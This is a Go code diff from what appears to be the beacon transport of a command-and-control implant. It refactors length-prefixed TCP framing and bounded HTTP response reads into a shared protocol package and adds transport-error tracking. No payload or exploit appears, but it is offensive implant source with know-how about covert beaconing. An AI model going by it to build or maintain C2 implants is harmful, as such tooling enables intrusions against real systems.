@@ -4,7 +4,6 @@ import (
 	"bytes"
 	"crypto/hmac"
 	"encoding/base64"
-	"encoding/binary"
 	"encoding/json"
 	"fmt"
 	"io"
@@ -15,12 +14,43 @@ import (
 	"strings"
 	"sync/atomic"
 	"time"
+
+	"github.com/r0si/sovereign/pkg/protocol"
 )
 
 // maxBeaconResponseBytes bounds a single C2 response. The server caps beacon
 // envelopes well below this; the limit exists so a rogue endpoint cannot turn
 // the implant into an unbounded buffer.
-const maxBeaconResponseBytes = 16 << 20 // 16 MiB
+const maxBeaconResponseBytes = protocol.MaxBeaconFrameSize
+
+func writeBeaconFrame(w io.Writer, body []byte) error {
+	return protocol.WriteFrame(w, body, maxBeaconResponseBytes)
+}
+
+func readBeaconFrame(r io.Reader) ([]byte, error) {
+	return protocol.ReadFrame(r, maxBeaconResponseBytes)
+}
+
+func readBoundedBeaconResponse(r io.Reader) ([]byte, error) {
+	return readBoundedBeaconResponseLimit(r, maxBeaconResponseBytes)
+}
+
+func readBoundedBeaconResponseLimit(r io.Reader, limit int) ([]byte, error) {
+	if limit <= 0 {
+		return nil, fmt.Errorf("invalid beacon response limit %d", limit)
+	}
+	data, err := io.ReadAll(io.LimitReader(r, int64(limit)+1))
+	if err != nil {
+		return nil, err
+	}
+	if len(data) == 0 {
+		return nil, fmt.Errorf("empty beacon response")
+	}
+	if len(data) > limit {
+		return nil, fmt.Errorf("beacon response exceeds %d bytes", limit)
+	}
+	return data, nil
+}
 
 // HTTP failure state is shared by the beacon loop. It is intentionally
 // best-effort: parallel mode may overwrite it, but the only consumers are the
@@ -28,10 +58,24 @@ const maxBeaconResponseBytes = 16 << 20 // 16 MiB
 var (
 	lastHTTPStatus        atomic.Int32 // 0 = no response, otherwise last HTTP status
 	lastHTTPRetryDeadline atomic.Int64 // UnixNano; 0 = none
+	lastTransportError    atomic.Value // string; last datagram/transport failure
 	// peerCanInflate is learned from the server's authenticated response. Only
 	// after that arrives does the agent gzip its own beacon plaintexts.
 	peerCanInflate atomic.Bool
 )
+
+func noteTransportError(reason string) {
+	lastTransportError.Store(reason)
+}
+
+func transportErrorSnapshot() string {
+	if value := lastTransportError.Load(); value != nil {
+		if reason, ok := value.(string); ok {
+			return reason
+		}
+	}
+	return ""
+}
 
 const maxHTTPRetryAfter = 5 * time.Minute
 
@@ -316,17 +360,12 @@ func sendToC2(idx int, body []byte) []byte {
 		return nil
 	}
 
-	// Bound the response: a hostile or misconfigured endpoint must not be
-	// able to make the implant buffer an arbitrary amount of memory. Read one
-	// byte past the cap so an oversized body is detected instead of silently
-	// truncated into a corrupt envelope.
-	data, err := io.ReadAll(io.LimitReader(resp.Body, maxBeaconResponseBytes+1))
+	// Read one byte past the shared cap so an oversized body is rejected rather
+	// than silently truncated into a corrupt envelope.
+	data, err := readBoundedBeaconResponse(resp.Body)
 	if err != nil {
-		return nil
-	}
-	if len(data) > maxBeaconResponseBytes {
 		if Debug {
-			fmt.Printf("[!] Beacon response from %s exceeds %d bytes; refusing\n", url, maxBeaconResponseBytes)
+			fmt.Printf("[!] Beacon response from %s refused: %v\n", url, err)
 		}
 		return nil
 	}
@@ -464,25 +503,11 @@ func sendTCPBeaconAt(raw, addr, scheme string, body []byte) []byte {
 	defer conn.Close()
 	conn.SetDeadline(time.Now().Add(30 * time.Second))
 
-	// Write length (BE) + body
-	if err := binary.Write(conn, binary.BigEndian, uint32(len(body))); err != nil {
+	if err := writeBeaconFrame(conn, body); err != nil {
 		return nil
 	}
-	if _, err := conn.Write(body); err != nil {
-		return nil
-	}
-
-	// Read response length
-	var rlen uint32
-	if err := binary.Read(conn, binary.BigEndian, &rlen); err != nil {
-		return nil
-	}
-	if rlen == 0 || rlen > 16*1024*1024 {
-		return nil
-	}
-
-	rbuf := make([]byte, rlen)
-	if _, err := io.ReadFull(conn, rbuf); err != nil {
+	rbuf, err := readBeaconFrame(conn)
+	if err != nil {
 		return nil
 	}
 	// Mirror the HTTP transport: strip any malleable prepend/append cover the
